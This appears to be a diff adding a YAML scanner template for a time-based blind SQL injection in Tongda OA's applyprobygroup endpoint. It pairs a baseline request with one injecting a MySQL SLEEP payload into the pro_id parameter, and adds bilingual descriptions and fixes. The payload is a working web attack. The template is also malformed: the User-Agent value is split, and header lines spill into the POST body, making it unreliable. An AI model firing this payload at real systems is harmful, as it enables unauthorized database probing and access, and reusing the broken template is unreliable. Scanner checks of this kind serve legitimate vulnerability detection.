@@ -1,0 +1,98 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-1365
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /general/appbuilder/web/officeproduct/productapply/applyprobygroup
+    Headers: |-
+      X-Requested-With: XMLHttpRequest
+      UserAgent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_11_2) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/83.0.4103.103 Safar
+      Content-Type: application/x-www-form-urlencoded
+    PostData: |-
+      i/537.36
+      Content-Type: application/x-www-form-urlencoded; charset=UTF-8
+      Accept-Language: en,zh-CN;q=0.9,zh;q=0.8
+      Connection: close
+
+      arr[5][pro_id]=151' AND (SELECT 8770 FROM (SELECT(0))STfQ) AND 'nbmT'='nbmT
+    AdditionalParams: ""
+    Remark: 基线步骤：延时表达式替换为 0，测量响应耗时
+    ExecuteCondition: ""
+  - Method: POST
+    Url: /general/appbuilder/web/officeproduct/productapply/applyprobygroup
+    Headers: |-
+      X-Requested-With: XMLHttpRequest
+      UserAgent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_11_2) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/83.0.4103.103 Safar
+      Content-Type: application/x-www-form-urlencoded
+    PostData: |-
+      i/537.36
+      Content-Type: application/x-www-form-urlencoded; charset=UTF-8
+      Accept-Language: en,zh-CN;q=0.9,zh;q=0.8
+      Connection: close
+
+      arr[5][pro_id]=151' AND (SELECT 8770 FROM (SELECT(SLEEP(5)))STfQ) AND 'nbmT'='nbmT
+    AdditionalParams: ""
+    Remark: 注入步骤：拼接延时载荷（仅延时探测，不取数）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: time
+    ResponseIndex: 1
+    Target: body
+    Condition: gt_baseline
+    Content: ""
+    Logic: ""
+    DeltaMs: 4000
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 75
+Author: TestSecScan
+CweId: CWE-89
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - php
+Tech:
+  - tongda
+Tags:
+  - sqli
+  - blind-sqli
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 通达OApro_id存在前台SQL注入漏洞
+    Description: |-
+      通达OA（Office Anywhere网络智能办公系统）是由北京通达信科科技有限公司自主研发的协同办公自动化软件，是与中国企业管理实践相结合形成的综合管理办公平台。通达OA为各行业不同规模的众多用户提供信息化管理能力，包括流程审批、行政办公、日常事务、数据统计分析、即时通讯、移动办公等，帮助广大用户降低沟通和管理成本，提升生产和决策效率。通达OA pro_id存在前台SQL注入漏洞,攻击者通过漏洞可以获取数据库信息。
+      基线时间盲注：第 1 步将延时表达式替换为 0 作基线；第 2 步注入 MySQL SLEEP 延时 5 秒；注入趟耗时 ≥ 基线 + 4000ms 即判定。基线同趟实测，只做延时探测不取数。
+      后端不支持该延时函数、接口需鉴权或网络抖动过大时漏报/偶发误判，命中后建议复核。
+    Solution: 使用参数化查询/预编译语句；对输入做类型与格式校验；数据库账号最小权限；升级官方修复版本。
+    AffectedProducts: app.name="通达 OA"
+  en:
+    Name: Tongda OA SQL Injection (Time-based Blind)
+    Description: |-
+      Baseline time-based blind: step 1 replaces the delay expression with 0 as baseline; step 2 injects MySQL SLEEP delay of 5 s; >= baseline + 4000 ms confirms it. Delay probing only.
+      Misses when the backend lacks the delay function or the endpoint requires authentication; verify after a hit.
+    Solution: Use parameterized queries/prepared statements; validate input types; least-privilege DB accounts; upgrade to the official fixed version.
+    AffectedProducts: Tongda OA
+PocType: yaml
+AddTime: 2026-09-29T00:00:00+08:00
+References: https://www.cnvd.org.cn/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 2
+SearchText: ""
+Hash: ""
+Vip: 0
